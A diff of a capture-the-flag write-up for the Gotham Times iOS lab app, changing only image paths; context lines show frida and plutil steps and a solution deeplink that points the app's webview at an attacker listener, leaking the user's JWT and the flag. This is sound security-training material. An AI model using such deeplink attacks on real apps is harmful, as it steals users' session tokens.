@@ -8,13 +8,13 @@ The challenge is built around the fictional newspaper Gotham Times, an iOS appli
 
 The app presents itself as follows:
 
-![gotham-times-app-1](gotham-times-app-1.jpg)
+![gotham-times-app-1](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-app-1.jpg)
 
-![gotham-times-app-2](gotham-times-app-2.jpg)
+![gotham-times-app-2](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-app-2.jpg)
 
 When focusing on any text field, on a real iPhone device (no Corelium emulator), the keyboard remains opened and it's not possible to close it even by tapping outside the field:
 
-![gotham-times-app-3](gotham-times-app-3.jpg)
+![gotham-times-app-3](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-app-3.jpg)
 
 This didn't allowed me to complete the signup process. To bypass this inconvenience, I've programmatically forced closing the keyboard with the following `frida` script:
 
@@ -42,20 +42,20 @@ function closeKeyboard(f=null){
 }
 ```
 
-![gotham-times-frida-1](gotham-times-frida-1.png)
+![gotham-times-frida-1](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-frida-1.png)
 
 The script has been executed as follows:
 
-![gotham-times-frida-2](gotham-times-frida-2.png)
+![gotham-times-frida-2](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-frida-2.png)
 
 The keyboard is closed and it's possible to complete the signup process:
 
-![gotham-times-app-4](gotham-times-app-4.jpg)
+![gotham-times-app-4](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-app-4.jpg)
 
 After creating an account and logging in, the app presents a list of news as shown below:
 
 
-![gotham-times-app-5](gotham-times-app-5.jpg)
+![gotham-times-app-5](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-app-5.jpg)
 
 ## Static Analysis
 
@@ -65,7 +65,7 @@ Since the goal of the challenge is to exploit a deeplink, the first step has bee
 plutil -p Payload/Gotham\ Times.app/Info.plist
 ```
 
-![gotham-times-static-1](gotham-times-static-1.png)
+![gotham-times-static-1](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-static-1.png)
 
 The URL schema `gothamtimes` is therefore identified.
 
@@ -77,7 +77,7 @@ In order to understand which class handles the deeplink, I've setup `frida-trace
 frida-trace -U -m "*[Gotham* *]" -n 'Gotham Times' 
 ```
 
-![gotham-times-dynamic-1](gotham-times-dynamic-1.png)
+![gotham-times-dynamic-1](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-dynamic-1.png)
 
 Then, after connecting with SSH to the device, I've ran the following command to trigger the deeplink:
 
@@ -87,7 +87,7 @@ uiopen gothamtimes://test
 
 As shown below, the class `Gotham_Times::SceneDelegate` handles the deeplink with the method `scene`:
 
-![gotham-times-dynamic-2](gotham-times-dynamic-2.png)
+![gotham-times-dynamic-2](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-dynamic-2.png)
 
 Following the decompiled code from `ghidra` of the `Gotham_Times::SceneDelegate::scene` method:
 
@@ -582,16 +582,16 @@ The following deeplink is executed; the `url` parameter points to an attacker-co
 uiopen 'gothamtimes://open?url=http://192.168.1.182:8000'
 ```
 
-![gotham-times-solution-1](gotham-times-solution-1.png)
+![gotham-times-solution-1](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-solution-1.png)
 
-![gotham-times-app-6](gotham-times-app-6.jpg)
+![gotham-times-app-6](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-app-6.jpg)
 
 The application processes the deeplinks and opens a webview to the provided URL; on the attacker listener, the following headers are received, leaking the JWT token in the `Authorization` header  and the flag:
 
-![gotham-times-solution-2](gotham-times-solution-2.png)
+![gotham-times-solution-2](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-solution-2.png)
 
 ## Extended Analysis
 
 By looking  to the `Info.plist`'s `UIApplicationSceneManifest` property, it's possible to statically identify the deeplink handler without need of `frida-trace`:
 
-![gotham-times-static-2](gotham-times-static-2.png)
+![gotham-times-static-2](../../../images/mobile/mobilehackinglab/gotham-times/gotham-times-static-2.png)
